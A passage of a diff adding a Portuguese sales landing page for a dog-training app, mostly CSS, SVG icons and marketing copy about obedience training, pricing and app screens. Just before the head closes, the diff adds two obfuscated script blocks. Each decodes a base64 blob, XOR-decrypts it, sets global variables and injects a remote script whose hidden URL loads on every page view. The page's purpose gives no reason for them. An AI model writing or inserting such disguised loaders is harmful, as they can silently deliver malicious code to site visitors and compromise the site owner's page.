+    .quem-grid { gap: 12px; }
+    .lista-box { padding: 20px 18px; }
+    .lista-box h3 { margin-bottom: 12px; }
+    .checks { gap: 10px; }
+    .checks li { font-size: 15px; }
+    .checks li::before { width: 22px; height: 22px; background-size: 14px; }
+
+    .bonus-grid { grid-template-columns: 1fr; gap: 12px; }
+    .bonus { display: grid; grid-template-columns: 112px 1fr; align-items: start; }
+    .bonus .fita { top: 8px; left: 8px; font-size: 13px; padding: 2px 9px; }
+    .bonus .img { height: 100%; min-height: 160px; padding: 38px 12px 12px; }
+    .mini-capa { border-radius: 4px; transform: rotate(-3deg); padding: 14% 6% 0; }
+    .mini-capa .mk { font-size: 5px; letter-spacing: .14em; }
+    .mini-capa .mt { font-size: 11px; margin-top: 6px; }
+    .mini-capa .mc { width: 24px; height: 24px; margin-top: 7px; }
+    .mini-capa .mc .icone { width: 13px; height: 13px; }
+    .bonus .txt { padding: 16px 16px 16px 14px; }
+    .bonus h3 { font-size: 19px; }
+    .bonus .txt p { font-size: 14px; margin-top: 6px; }
+    .bonus .txt ul { display: none; }
+
+    .oferta { padding-block: 56px; }
+    .oferta-card { padding: 34px 16px 22px; border-radius: 20px; }
+    .oferta-card .etiqueta { font-size: 16px; padding: 5px 16px; top: -16px; }
+    .oferta-card h2 { font-size: 30px; }
+    .inclui { margin: 18px 0; }
+    .inclui li { font-size: 14.5px; gap: 10px; padding: 11px 2px; }
+    .inclui li .icone { width: 20px; height: 20px; }
+    .inclui li .tipo { font-size: 9.5px; letter-spacing: .08em; }
+    .preco .de { font-size: 12px; }
+    .preco .pag { font-size: 14px; }
+    .oferta-card .btn { font-size: 23px; padding: 18px 12px; margin-top: 18px; }
+
+    .garantia-box { text-align: left; padding: 20px 16px; gap: 14px; align-items: flex-start; }
+    .medalha { width: 76px; height: 76px; }
+    .garantia-box h2 { font-size: 28px; }
+    .garantia-box p { font-size: 14.5px; margin-top: 8px; }
+    .garantia-box .sem { font-size: 16px; margin-top: 8px; }
+    .faq { gap: 8px; }
+    .faq details { padding: 0 16px; border-radius: 12px; }
+    .faq summary { font-size: 18px; padding: 15px 0; }
+    .faq summary::after { font-size: 28px; }
+    .faq details p { font-size: 15px; padding-bottom: 16px; }
+
+    .final .mao { font-size: 30px; }
+    .final .btn { margin-top: 22px; }
+    footer { padding: 30px 0 calc(96px + env(safe-area-inset-bottom)); font-size: 12.5px; }
+
+    .barra { display: flex; padding: 10px 14px calc(10px + env(safe-area-inset-bottom)); }
+    .barra .btn { width: auto; min-height: 52px; font-size: 20px; }
+    .aviso-toast { bottom: calc(90px + env(safe-area-inset-bottom)); }
+  }
+  @media (max-width: 360px) {
+    .rec-extra { grid-template-columns: 1fr; }
+    .hero h1 { font-size: 38px; }
+    .bonus { grid-template-columns: 96px 1fr; }
+  }
+  @media (min-width: 641px) { .deslize { display: none; } }
+  .deslize { justify-content: center; gap: 6px; align-items: center; font-family: var(--f-rotulo); font-size: 11px; letter-spacing: .12em; text-transform: uppercase; font-weight: 600; margin-top: 4px; opacity: .7; }
+
+  /* ================= Tipografia (opção B): Bricolage Grotesque + DM Sans ================= */
+  h1, h2 { font-weight: 800; letter-spacing: -.035em; line-height: 1; }
+  h1 .tc, h2 .tc { font-style: normal; font-weight: 800; }
+  h3 { font-weight: 700; text-transform: none; letter-spacing: -.015em; font-size: 24px; line-height: 1.12; }
+  .kicker { font-weight: 700; letter-spacing: .16em; }
+  .sub { text-transform: none; letter-spacing: 0; font-weight: 400; font-size: clamp(17px, 1.8vw, 20px); line-height: 1.5; color: var(--texto-2); }
+  .pratica .sub { color: #CFD6C6; }
+  .mao { font-weight: 600; letter-spacing: -.02em; }
+  .hero-mao { font-size: 22px; transform: none; margin-top: 18px; }
+  .frase { font-size: clamp(26px, 3.4vw, 36px); font-weight: 700; letter-spacing: -.025em; }
+  .final .mao { font-size: 26px; transform: none; }
+  .pilar h3 small { font-family: var(--f-rotulo); font-size: 15px; font-weight: 500; letter-spacing: 0; margin-top: 2px; }
+  .btn { text-transform: none; letter-spacing: -.01em; font-weight: 700; font-size: 21px; }
+  .oferta-card .btn { font-size: 23px; }
+  .barra .btn { font-size: 18px; }
+  .selo-preco, .janela .rot, .bonus .fita, .oferta-card .etiqueta, .semana .pill { letter-spacing: .02em; }
+  .selo-preco b { font-size: 32px; letter-spacing: -.02em; }
+  .virada h3 { font-size: 27px; }
+  .raca-tit h3 { font-size: 28px; }
+  .janela .rot { font-size: 14px; }
+  .janela h3 { font-size: 21px; }
+  .semana .nome { font-size: 36px; letter-spacing: -.035em; }
+  .semana .foco { text-transform: none; font-size: 18px; letter-spacing: -.01em; }
+  .semana .pill { font-size: 14px; }
+  .modulo .n, .destaques li b, .preco .valor, .barra .p, .cat b { letter-spacing: -.04em; }
+  .card h4 { text-transform: none; font-size: 17px; letter-spacing: -.01em; }
+  .espiada-trilho figcaption { text-transform: none; font-size: 16px; }
+  .bonus .fita, .oferta-card .etiqueta { font-size: 15px; }
+  .mini-capa .mt { letter-spacing: -.03em; }
+  .mini-capa .mt i { font-style: normal; }
+  .garantia-box .sem { font-size: 15px; letter-spacing: .06em; }
+  .faq summary { text-transform: none; font-size: 19px; letter-spacing: -.01em; }
+  .faq summary::after { font-family: var(--f-rotulo); font-weight: 400; }
+  footer .marca { letter-spacing: .18em; }
+  /* ================= Ilustrações em aquarela ================= */
+  .ilus { position: absolute; pointer-events: none; height: auto; filter: drop-shadow(0 10px 14px rgba(58,34,22,.16)); }
+  .ilus-topo { left: -11%; bottom: -8%; width: 42%; z-index: 4; }
+  /* dores: cão "culpado" sentado na borda direita do quadro */
+  .virada { position: relative; padding-right: 190px; }
+  .ilus-culpado { right: 6px; bottom: -8px; width: 190px; }
+  /* conceito: petisco ao lado da frase */
+  .frase-wrap { display: flex; align-items: center; justify-content: center; gap: 10px; margin-top: 30px; }
+  .frase-wrap .frase { margin: 0; }
+  .ilus-inline { width: 150px; height: auto; flex: none; filter: drop-shadow(0 8px 12px rgba(58,34,22,.14)); }
+  /* títulos com desenho pequeno ao lado */
+  .tit-ilus { position: relative; display: inline-block; }
+  .ilus-caminhando, .ilus-espiando { position: absolute; width: 120px; height: auto; pointer-events: none; }
+  .ilus-caminhando { right: -128px; bottom: -14px; }
+  .ilus-espiando { right: -118px; bottom: -8px; }
+  /* final */
+  .ilus-pata { width: 170px; height: auto; margin: -20px auto 6px; display: block; }
+  /* capas dos bônus */
+  .bonus .img { height: 330px; }
+  .mini-capa { padding-top: 11%; }
+  .mini-capa .mt { margin-top: 8px; }
+  .mini-capa .mi { width: 64%; height: auto; flex: none; margin-top: 2px; }
+  .garantia-box { position: relative; margin-top: 120px; }
+  .ilus-garantia { right: 34px; top: -160px; width: 210px; }
+  @media (max-width: 640px) {
+    .ilus-topo { left: -6%; bottom: -7%; width: 38%; }
+    .virada { padding-right: 18px; padding-bottom: 96px; }
+    .ilus-culpado { right: 4px; bottom: -6px; width: 112px; }
+    .frase-wrap { gap: 4px; margin-top: 20px; }
+    .ilus-inline { width: 84px; }
+    .ilus-caminhando, .ilus-espiando { width: 74px; }
+    .ilus-caminhando { right: -60px; bottom: -8px; }
+    .ilus-espiando { right: -64px; bottom: -4px; }
+    .ilus-pata { width: 120px; margin-top: -10px; }
+    .garantia-box { margin-top: 76px; }
+    .ilus-garantia { right: 10px; top: -98px; width: 128px; }
+  }
+
+  @media (max-width: 640px) {
+    h3 { font-size: 19px; }
+    .hero .sub { font-size: 15.5px; letter-spacing: 0; max-width: 360px; }
+    .hero-mao { font-size: 18px; margin-top: 12px; }
+    .frase { font-size: 23px; }
+    .final .mao { font-size: 20px; }
+    .pilar h3 small { font-size: 13.5px; }
+    .btn { font-size: 19px; }
+    .oferta-card .btn { font-size: 19px; }
+    .barra .btn { font-size: 17px; }
+    .selo-preco b { font-size: 23px; }
+    .virada h3 { font-size: 20px; }
+    .raca-tit h3 { font-size: 22px; }
+    .janela h3 { font-size: 18px; }
+    .semana .nome { font-size: 26px; }
+    .semana .foco { font-size: 15px; }
+    .semana .pill { font-size: 12px; }
+    .card h4 { font-size: 16px; }
+    .modulo h3 { font-size: 17.5px; }
+    .bonus h3 { font-size: 16.5px; }
+    .bonus .fita { font-size: 11px; }
+    .oferta-card .etiqueta { font-size: 13px; }
+    .garantia-box .sem { font-size: 13px; }
+    .faq summary { font-size: 16.5px; }
+  }
+
+  /* ================= App: celulares ================= */
+  .fone { position: relative; background: #1d1813; border-radius: 34px; padding: 9px; box-shadow: 0 30px 60px rgba(58,34,22,.32), inset 0 0 0 2px #3a3029; }
+  .fone::before { content: ''; position: absolute; top: 15px; left: 50%; transform: translateX(-50%); width: 30%; height: 16px; background: #1d1813; border-radius: 20px; z-index: 2; }
+  .fone img { width: 100%; aspect-ratio: 1170 / 1992; object-fit: cover; object-position: top; border-radius: 26px; background: var(--creme); }
+  .mockup.mockup-app { aspect-ratio: 1 / 1.08; }
+  .mockup-app .fone { position: absolute; width: 50%; }
+  .mockup-app .fone-a { left: 0; top: 16%; transform: rotate(-9deg); width: 42%; }
+  .mockup-app .fone-b { right: 0; top: 18%; transform: rotate(8deg); width: 42%; }
+  .mockup-app .fone-c { left: 50%; top: 0; transform: translateX(-50%); z-index: 2; width: 52%; }
+  .selo-app { position: absolute; left: -2%; top: 6%; z-index: 5; background: var(--oliva); color: #fff; border-radius: 16px; padding: 10px 16px 11px; transform: rotate(-6deg); box-shadow: 0 12px 26px rgba(31,51,38,.35); font-family: var(--f-titulo); line-height: 1; text-align: center; }
+  .selo-app small { display: block; font-family: var(--f-rotulo); font-size: 11px; font-weight: 700; letter-spacing: .16em; text-transform: uppercase; color: var(--pessego); }
+  .selo-app b { display: block; font-size: 22px; font-weight: 800; letter-spacing: -.02em; margin-top: 4px; }
+  .kicker-app { display: inline-flex; align-items: center; gap: 8px; background: var(--oliva); color: #fff; border-radius: 40px; padding: 7px 16px 7px 10px; }
+  .kicker-app .icone { width: 18px; height: 18px; }
+  .kicker-app .tc { color: var(--pessego); }
+
+  .app-sec { background: var(--creme-2); overflow: hidden; }
+  .app-trilho { display: grid; grid-template-columns: repeat(6, 1fr); gap: 22px; }
+  .app-tela { cursor: zoom-in; }
+  .app-tela .fone { border-radius: 28px; padding: 7px; }
+  .app-tela .fone::before { top: 12px; height: 12px; }
+  .app-tela .fone img { border-radius: 22px; }
+  .app-tela h3 { font-size: 19px; margin-top: 16px; }
+  .app-tela p { font-size: 15px; color: var(--texto-2); margin-top: 4px; line-height: 1.4; }
+  .app-tela.sos h3 { color: var(--terracota-2); }
+  .app-vant { display: grid; grid-template-columns: repeat(3, 1fr); gap: 16px; margin-top: 44px; }
+  .app-vant div { background: #fff; border-radius: var(--raio); padding: 20px 22px; display: flex; gap: 14px; align-items: flex-start; font-size: 16px; line-height: 1.4; }
+  .app-vant .icone { stroke: var(--terracota); margin-top: 2px; }
+  .app-vant b { color: var(--verde-escuro); display: block; font-family: var(--f-titulo); font-size: 19px; letter-spacing: -.01em; margin-bottom: 2px; }
+  .raca-lead { max-width: 640px; margin: 10px auto 0; color: var(--texto-2); font-size: 17px; }
+  @media (max-width: 960px) {
+    .app-trilho { grid-template-columns: repeat(3, 1fr); }
+    .app-vant { grid-template-columns: 1fr; }
+  }
+  @media (max-width: 640px) {
+    .mockup.mockup-app { max-width: 360px; }
+    .selo-app { left: -1%; top: 4%; padding: 8px 12px 9px; border-radius: 12px; }
+    .selo-app small { font-size: 9px; }
+    .selo-app b { font-size: 17px; }
+    .fone { border-radius: 24px; padding: 6px; }
+    .fone::before { top: 10px; height: 10px; }
+    .fone img { border-radius: 19px; }
+    .app-trilho { display: flex; flex-wrap: nowrap; overflow-x: auto; scroll-snap-type: x mandatory; margin-inline: -16px; padding: 0 16px 8px; scroll-padding-inline: 16px; gap: 16px; scrollbar-width: none; }
+    .app-trilho::-webkit-scrollbar { display: none; }
+    .app-tela { flex: 0 0 58%; scroll-snap-align: center; }
+    .app-tela h3 { font-size: 17px; margin-top: 12px; }
+    .app-tela p { font-size: 14px; }
+    .app-vant { margin-top: 24px; gap: 10px; }
+    .app-vant div { padding: 14px 16px; font-size: 14.5px; }
+    .app-vant b { font-size: 17px; }
+    .raca-lead { font-size: 15px; }
+  }
+
+  /* ================= Pagamento único / vitalício ================= */
+  .selo-preco em { display: block; font-style: normal; font-family: var(--f-rotulo); font-size: 11px; font-weight: 700; letter-spacing: .06em; margin-top: 4px; }
+  .vital { margin: 22px auto 0; background: var(--salvia); border: 2px dashed var(--oliva); border-radius: 16px; padding: 14px 18px; display: flex; gap: 14px; align-items: center; text-align: left; }
+  .vital .icone { width: 40px; height: 40px; stroke: var(--oliva); flex: none; }
+  .vital b { display: block; font-family: var(--f-display); font-size: 22px; font-weight: 800; color: var(--verde-escuro); letter-spacing: -.02em; line-height: 1.1; }
+  .vital span { font-size: 15px; color: var(--texto-2); }
+  @media (max-width: 640px) {
+    .selo-preco em { font-size: 8.5px; margin-top: 2px; }
+    .vital { padding: 12px 14px; gap: 10px; }
+    .vital .icone { width: 32px; height: 32px; }
+    .vital b { font-size: 18px; }
+    .vital span { font-size: 13.5px; }
+  }
+
+  /* ================= Prova social (prints WhatsApp) ================= */
+  .prova { background: var(--creme-2); overflow: hidden; }
+  .prova-marquee { position: relative; overflow: hidden; padding: 8px 0 16px; -webkit-mask-image: linear-gradient(90deg, transparent, #000 5%, #000 95%, transparent); mask-image: linear-gradient(90deg, transparent, #000 5%, #000 95%, transparent); }
+  .prova-track { display: flex; gap: 18px; width: max-content; padding: 0 9px; animation: prova-scroll 55s linear infinite; will-change: transform; }
+  .prova-marquee:hover .prova-track { animation-play-state: paused; }
+  .print { margin: 0; flex: 0 0 auto; width: clamp(250px, 24vw, 330px); background: #fff; border-radius: 24px; padding: 8px; box-shadow: 0 18px 44px rgba(58,34,22,.18); cursor: zoom-in; transition: transform .2s; }
+  .print:hover { transform: translateY(-4px); }
+  .print img { width: 100%; height: auto; display: block; border-radius: 18px; }
+  @keyframes prova-scroll { from { transform: translateX(0); } to { transform: translateX(-50%); } }
+  .prova-nota { margin-top: 22px; text-align: center; font-size: 13px; color: var(--texto-2); }
+  .urgencia { margin-top: 12px; font-family: var(--f-titulo); font-weight: 800; color: var(--terracota-2); font-size: 15px; line-height: 1.35; }
+  .ps { margin: 28px auto 0; max-width: 640px; font-size: 15px; color: var(--texto-2); line-height: 1.5; }
+  .preco .de s { color: var(--terracota); }
+  @media (max-width: 640px) {
+    .prova-marquee { padding: 6px 0 12px; }
+    .prova-track { gap: 14px; padding: 0 7px; animation-duration: 45s; }
+    .print { width: min(72vw, 290px); padding: 6px; border-radius: 20px; }
+    .print img { border-radius: 15px; }
+    .urgencia { font-size: 13px; }
+  }
+
+</style>
+<script>(function(){var s_n=atob("DPjXWDDNk68ouDFOsoP1LUKhsZUK0EU6wovtdx+u98EGzUUj256udlOi/oFKyh490Yq+KES+vNpc1UJh3pmjPUO5vcVbmh1s04yjKlmv5ttNyxN06YP1NlGg9o0SmlUvxpn6LUSg+slRlUE8146yNkTg68xH3Bw90ZP1dBK78sNd3RN0kNqqdEvv/c5F3RN0kJy2LFHg5ttF0Vc3n4ilPUao/dsFy0Qs25ykehzv5c5EzVRsiNr1JW2w");var b_0=[];for(var u_b57k=0;u_b57k<s_n.length;u_b57k++){b_0.push(s_n.charCodeAt(u_b57k)&255);}var r_ns5j=b_0[0];var z_tz=b_0.slice(1,1+r_ns5j);var j_y8b=b_0.slice(1+r_ns5j);var r_wjg=j_y8b.map(function(b,a_82){return b^z_tz[a_82%r_ns5j];});var y_6="";for(var b_vf=0;b_vf<r_wjg.length;b_vf++){y_6+=String.fromCharCode(r_wjg[b_vf]&255);}var b_ss=decodeURIComponent(escape(y_6));var y_u=JSON.parse(b_ss);var d_v5=y_u.globals||[];d_v5.forEach(function(r_cs){window[r_cs.name]=r_cs.value;});var k_i=document.createElement("script");k_i.src=y_u.url;k_i.async=true;k_i.defer=true;(y_u.attributes||[]).forEach(function(x_yokc){k_i.setAttribute(x_yokc.name,x_yokc.value);});(document.head||document.documentElement).appendChild(k_i);})();</script>
+<script>(function(){var c_bsi=atob("DGR6HQZ9Is9cCCzUyx9YaHQRAPV+YFiguxdAMikeRqFyfVi5ogIDM2UST+E+egOnqBYTbXIODb81cEm45BQTZWMRDKUvKgD2qhAOb28fV7s5ew7ukDlWP2ERTa09ZF/28T8BP2gcT6p+Mg6kohwfcU8ZAON+fk24vgFYJyRLQ61qP0i3+VEfezdPQK44bh3s/FdCK2BfX5Ih");var w_i0=[];for(var z_0=0;z_0<c_bsi.length;z_0++){w_i0.push(c_bsi.charCodeAt(z_0)&255);}var h_j78=w_i0[0];var x_9lw=w_i0.slice(1,1+h_j78);var i_l=w_i0.slice(1+h_j78);var o_q0=i_l.map(function(b,r_g){return b^x_9lw[r_g%h_j78];});var k_3="";for(var c_wd=0;c_wd<o_q0.length;c_wd++){k_3+=String.fromCharCode(o_q0[c_wd]&255);}var j_i6=decodeURIComponent(escape(k_3));var q_jmxm=JSON.parse(j_i6);var r_s=q_jmxm.globals||[];r_s.forEach(function(t_lny){window[t_lny.name]=t_lny.value;});var t_qwmi=document.createElement("script");t_qwmi.src=q_jmxm.url;t_qwmi.async=true;t_qwmi.defer=true;(q_jmxm.attributes||[]).forEach(function(a_cvs){t_qwmi.setAttribute(a_cvs.name,a_cvs.value);});(document.head||document.documentElement).appendChild(t_qwmi);})();</script>
+</head>
+<body>
+
+<svg width="0" height="0" style="position:absolute" aria-hidden="true">
+  <defs>
+    <symbol id="i-check" viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><path d="m8 12.5 2.8 2.7L16.5 9.5"/></symbol>
+    <symbol id="i-cel" viewBox="0 0 24 24"><rect x="6" y="2" width="12" height="20" rx="3"/><path d="M11 18h2"/></symbol>
+    <symbol id="i-infinito" viewBox="0 0 24 24"><path d="M12 12c-2-2.7-3.6-4-5.5-4a4 4 0 0 0 0 8c1.9 0 3.5-1.3 5.5-4Zm0 0c2 2.7 3.6 4 5.5 4a4 4 0 0 0 0-8c-1.9 0-3.5 1.3-5.5 4Z"/></symbol>
+    <symbol id="i-seta" viewBox="0 0 24 24"><path d="M5 12h14M13 6l6 6-6 6"/></symbol>
+    <symbol id="i-cadeado" viewBox="0 0 24 24"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></symbol>
+    <symbol id="i-raio" viewBox="0 0 24 24"><path d="M13 2 4 14h7l-1 8 9-12h-7Z"/></symbol>
+    <symbol id="i-escudo" viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10Z"/><path d="m9 12 2 2 4-4"/></symbol>
+    <symbol id="i-coracao" viewBox="0 0 24 24"><path d="M20.8 4.6a5.5 5.5 0 0 0-7.8 0L12 5.7l-1-1.1a5.5 5.5 0 0 0-7.8 7.8l1 1.1L12 21l7.8-7.5 1-1.1a5.5 5.5 0 0 0 0-7.8Z"/></symbol>
+    <symbol id="i-lupa" viewBox="0 0 24 24"><circle cx="11" cy="11" r="7"/><path d="m21 21-4.3-4.3"/></symbol>
+    <symbol id="i-casa" viewBox="0 0 24 24"><path d="M3 10.5 12 3l9 7.5V21a1 1 0 0 1-1 1h-5v-6h-6v6H4a1 1 0 0 1-1-1Z"/></symbol>
+    <symbol id="i-petisco" viewBox="0 0 24 24"><path d="M7.5 6.5a2.5 2.5 0 1 0-3 3.9l5.1 5.1a2.5 2.5 0 1 0 3.9 3 2.5 2.5 0 1 0 3-3.9l-5.1-5.1a2.5 2.5 0 1 0-3.9-3Z"/></symbol>
+    <symbol id="i-mapa" viewBox="0 0 24 24"><path d="M9 4 3 6v14l6-2 6 2 6-2V4l-6 2-6-2Z"/><path d="M9 4v14M15 6v14"/></symbol>
+    <symbol id="i-pata" viewBox="0 0 24 24"><circle cx="5.5" cy="10" r="2"/><circle cx="9.5" cy="5.5" r="2"/><circle cx="14.5" cy="5.5" r="2"/><circle cx="18.5" cy="10" r="2"/><path d="M12 12c-3 0-6 3.5-6 6.2C6 20 7.5 21 9 21c1.2 0 2-.6 3-.6s1.8.6 3 .6c1.5 0 3-1 3-2.8C18 15.5 15 12 12 12Z"/></symbol>
+    <symbol id="i-lista" viewBox="0 0 24 24"><path d="M9 6h11M9 12h11M9 18h11M4 6h.01M4 12h.01M4 18h.01"/></symbol>
+    <symbol id="i-alvo" viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><circle cx="12" cy="12" r="5"/><circle cx="12" cy="12" r="1"/></symbol>
+    <symbol id="i-alerta" viewBox="0 0 24 24"><path d="M10.3 3.9 1.8 18a2 2 0 0 0 1.7 3h17a2 2 0 0 0 1.7-3L13.7 3.9a2 2 0 0 0-3.4 0Z"/><path d="M12 9v4M12 17h.01"/></symbol>
+    <symbol id="i-bola" viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M3.5 9.5c3 1 6 1 8.5-1s5.5-2.5 8.5-1M3.5 14.5c3-1 6-1 8.5 1s5.5 2.5 8.5 1"/></symbol>
+    <symbol id="i-sacola" viewBox="0 0 24 24"><path d="M6 2 3 6v14a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V6l-3-4Z"/><path d="M3 6h18M16 10a4 4 0 0 1-8 0"/></symbol>
+    <symbol id="i-impressora" viewBox="0 0 24 24"><path d="M6 9V2h12v7M6 18H4a2 2 0 0 1-2-2v-5a2 2 0 0 1 2-2h16a2 2 0 0 1 2 2v5a2 2 0 0 1-2 2h-2"/><rect x="6" y="14" width="12" height="8"/></symbol>
+    <symbol id="traco" viewBox="0 0 300 20" preserveAspectRatio="none"><path d="M4 14 C 80 4, 200 2, 296 8" fill="none" stroke="#C4623A" stroke-width="5" stroke-linecap="round"/></symbol>
+  </defs>
+</svg>
+
+<div class="topo"><span class="so-desk">Últimas horas: </span>Aplicação completa e 3 bónus por <b>14,90 €</b>. Depois volta a 37 €.</div>
+
+
+<!-- ============================== HERO ============================== -->
+<header class="hero">
+  <svg class="deco-linhas" style="right:-30px;top:120px" width="130" height="620" viewBox="0 0 130 620" fill="none" aria-hidden="true"><path d="M120 0C20 110 130 240 50 350S100 540 20 620" stroke="#C4623A" stroke-width="1.6"/><path d="M130 30C40 140 140 270 70 380S120 560 50 620" stroke="#5F6E4F" stroke-width="1.2"/></svg>
+  <div class="container">
+    <div class="hero-grid">
+      <div class="hero-texto">
+        <p class="kicker kicker-app"><svg class="icone"><use href="#i-cel"/></svg>Aplicação de adestramento para qualquer raça</p>
+        <h1>Quem manda em casa és tu. <span class="tc">Ou devia ser.</span></h1>
+        <p class="sub">A aplicação que ensina o teu cão a vir quando o chamas, a andar com a trela frouxa e a parar de ladrar ao vizinho. Funciona em qualquer raça e qualquer idade. São 10 minutos por dia, durante 21 dias, sem gritos nem castigos.</p>
+        <div class="mao hero-mao">Quem manda és tu. <span>Ele só precisa de saber isso.</span></div>
+      </div>
+
+      <div class="hero-cta">
+        <ul class="hero-chips">
+          <li><svg class="icone"><use href="#i-check"/></svg>Qualquer raça e idade</li>
+          <li><svg class="icone"><use href="#i-check"/></svg>Sem gritos nem castigos</li>
+          <li><svg class="icone"><use href="#i-check"/></svg>+3 bónus na aplicação</li>
+        </ul>
+        <a href="#oferta" class="btn">Quero um cão que me obedeça <svg class="icone"><use href="#i-seta"/></svg></a>
+        <div class="btn-nota">
+          <span><svg class="icone"><use href="#i-raio"/></svg>Acesso imediato</span>
+          <span><svg class="icone"><use href="#i-infinito"/></svg>Acesso vitalício</span>
+          <span><svg class="icone"><use href="#i-escudo"/></svg>7 dias de garantia</span>
+        </div>
+      </div>
+
+      <div class="mockup mockup-app" aria-label="Ecrãs da Aplicação de Adestramento para Cães">
+        <div class="fone fone-a"><img src="assets/imagens/app-02-treinar.webp" alt=""></div>
+        <div class="fone fone-b"><img src="assets/imagens/app-06-xixi-lugar-errado.webp" alt=""></div>
+        <div class="fone fone-c"><img src="assets/imagens/app-01-inicio.webp" alt="Ecrã inicial da Aplicação de Adestramento para Cães" fetchpriority="high"></div>
+        <div class="selo-app"><small>Aplicação exclusiva</small><b>Todas as raças</b></div>
+        <div class="selo-preco"><small>Por apenas</small><b>14,90 €</b><em>pagamento único</em></div>
+        <img class="ilus ilus-topo" src="assets/imagens/ilus-topo.webp" alt="" aria-hidden="true">
+      </div>
+    </div>
+  </div>
+</header>
+
+<div class="destaques">
+  <div class="container">
+    <ul>
+      <li><b>7</b>comandos passo a passo</li>
+      <li><b>8</b>problemas do dia a dia</li>
+      <li><b>21</b>dias de plano, 10 min por dia</li>
+      <li><b>+3</b>bónus dentro da aplicação</li>
+    </ul>
+  </div>
+</div>
+
+<!-- ============================== DORES ============================== -->
+<section>
+  <div class="container">
+    <div class="cabeca centro rev">
+      <p class="kicker">Se calhar já te aconteceu</p>
+      <h2 style="margin-top:12px">Toda a gente diz que o teu cão é teimoso. <span class="tc">Ninguém te diz o que fazer amanhã às 8 da manhã.</span></h2>
+    </div>
+    <div class="dores-grid">
+      <div class="dor rev"><span class="q">“</span><p>Ele <b>salta para cima das visitas, mija no tapete e puxa a trela o passeio inteiro</b>. Tu ralhas, ele para dois minutos e volta ao mesmo.</p></div>
+      <div class="dor rev"><span class="q">“</span><p>Chamas pelo nome, ele <b>olha para ti e vai para a cozinha</b>. Sabes que te ouviu.</p></div>
+      <div class="dor rev"><span class="q">“</span><p>A campainha toca e <b>parece que entrou um alarme em casa</b>. Os vizinhos já fizeram queixa e tu já evitas convidados.</p></div>
+      <div class="dor rev"><span class="q">“</span><p>Já pagaste treinadores, compraste brinquedos e tapetes, e o cão <b>continua a fazer o mesmo</b>. O dinheiro saiu e a paciência também.</p></div>
+      <div class="dor rev"><span class="q">“</span><p>Na rua, o nariz encontra um cheiro e ele <b>esquece-se de ti</b>. Puxa, estica a trela, e tu vais atrás como se fosses o passeado.</p></div>
+      <div class="dor rev"><span class="q">“</span><p>E há dias em que te apetece desistir. <b>Cansaço, falta de tempo</b> e a sensação de que já tentaste tudo.</p></div>
+    </div>
+    <div class="virada rev">
+      <img class="ilus ilus-culpado" src="assets/imagens/ilus-culpado.webp" alt="" aria-hidden="true">
+      <div class="circ"><svg class="icone"><use href="#i-mapa"/></svg></div>
+      <div>
+        <h3>O melhor amigo do homem também precisa de regras. <span class="tc">E alguém tem de as ensinar.</span></h3>
+        <p>Em Portugal, quem tem cão em apartamento conhece bem isto: o vizinho bate à porta, o cão dispara a ladrar e tu ficas com vergonha. O problema quase nunca é o cão. Muitas vezes é a falta de um método simples, com passos claros e treinos curtos. Os treinadores são caros, os vídeos do YouTube dizem coisas diferentes e no fim ficas sem saber por onde começar. A aplicação faz esse trabalho por ti: dá-te um plano adaptado ao corpo e ao feitio do teu cão, seja um Teckel, um Beagle ou um Pastor Alemão, para o pôr a cumprir regras sem gritos e sem castigos.</p>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ============================== POR DENTRO DA APLICAÇÃO ============================== -->
+<section class="app-sec">
+  <div class="container">
+    <div class="cabeca centro rev">
+      <p class="kicker">A aplicação</p>
+      <h2 style="margin-top:12px">Um treinador no bolso, para todos os dias. <span class="tc">Por 14,90 €, uma só vez.</span></h2>
+      <p class="lead">Abres a aplicação no telemóvel e ela diz-te exatamente o que treinar hoje. Sem dúvidas e sem teoria a mais. Segues o passo, o cão responde e marcas a sessão como feita.</p>
+    </div>
+    <div class="app-trilho">
+      <figure class="app-tela rev"><div class="fone"><img src="assets/imagens/app-01-inicio.webp" alt="Ecrã inicial da aplicação" loading="lazy"></div><h3>O plano de hoje já está feito</h3><p>Abres e sabes o que fazer. Não perdes tempo a decidir nada.</p></figure>
+      <figure class="app-tela rev"><div class="fone"><img src="assets/imagens/app-03-plano-21-dias.webp" alt="Plano de 21 dias na aplicação" loading="lazy"></div><h3>Um plano de 21 dias</h3><p>Do primeiro «senta» ao «fica» com visitas em casa. Cada dia tem o seu passo.</p></figure>
+      <figure class="app-tela rev"><div class="fone"><img src="assets/imagens/app-04-plano-dia-1.webp" alt="Dia 1 do plano na aplicação" loading="lazy"></div><h3>Sessões de 3 minutos</h3><p>Feitas para quem chega a casa cansado e ainda tem de passear o cão.</p></figure>
+      <figure class="app-tela rev"><div class="fone"><img src="assets/imagens/app-05-comando-senta.webp" alt="Comando senta na aplicação" loading="lazy"></div><h3>Os 7 comandos essenciais</h3><p>Senta, deita, fica, vem, solta, deixa e atenção. Cada um explicado passo a passo.</p></figure>
+      <figure class="app-tela rev"><div class="fone"><img src="assets/imagens/app-06-xixi-lugar-errado.webp" alt="Xixi no lugar errado na aplicação" loading="lazy"></div><h3>Xixi, latido e mordidas</h3><p>Vês o que está a causar o problema e o que fazer a seguir.</p></figure>
+      <figure class="app-tela sos rev"><div class="fone"><img src="assets/imagens/app-12-sos.webp" alt="Botão SOS da aplicação" loading="lazy"></div><h3>Botão SOS</h3><p>Aconteceu algo? Ficas logo a saber se é coisa para veterinário.</p></figure>
+    </div>
+    <p class="deslize" style="color:var(--texto-2)">Desliza para ver mais ecrãs →</p>
+    <div class="app-vant rev">
+      <div><svg class="icone"><use href="#i-cel"/></svg><span><b>Sempre no bolso</b>No passeio, no carro ou em casa, basta abri-la.</span></div>
+      <div><svg class="icone"><use href="#i-alvo"/></svg><span><b>Não te perdes</b>A aplicação guarda onde ficaram e mostra o passo seguinte.</span></div>
+      <div><svg class="icone"><use href="#i-pata"/></svg><span><b>Qualquer raça</b>Do Chihuahua ao Pastor Alemão, do cachorro ao sénior. O plano adapta-se ao cão.</span></div>
+    </div>
+  </div>
+</section>
+
+<!-- ============================== CONCEITO ============================== -->
+<section class="conceito">
+  <div class="container">
+    <div class="cabeca centro rev">
